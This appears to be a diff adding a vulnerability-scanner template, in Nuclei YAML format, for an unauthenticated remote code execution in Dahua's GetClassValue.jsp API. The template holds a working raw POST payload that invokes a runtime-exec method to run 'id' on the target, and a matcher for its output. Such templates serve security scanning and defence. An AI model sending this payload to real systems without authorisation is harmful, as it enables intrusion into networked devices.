@@ -1,0 +1,26 @@
+id: dahua-icc-getclassvalue-rce
+info:
+  name: Dahua 'GetClassValue' - Remote Code Execution
+  severity: critical
+  tags:
+  - rce
+  - java
+  - dahua
+  - iot
+  - unauth
+  - vuln
+requests:
+- raw:
+  - "POST /evo-apigw/admin/API/Developer/GetClassValue.jsp HTTP/1.1\nHost: {{Hostname}}\nContent-Type: application/json\n\n\
+    {\n    \"data\": {\n        \"clazzName\": \"com.dahua.admin.util.RuntimeUtil\",\n        \"methodName\": \"syncexecReturnInputStream\"\
+    ,\n        \"fieldName\": [\"id\"]\n    }\n}\n"
+  matchers-condition: and
+  matchers:
+  - type: regex
+    part: body
+    condition: or
+    regex:
+    - uid=([0-9(a-z)]+) gid=([0-9(a-z)]+)
+  - type: status
+    status:
+    - 200
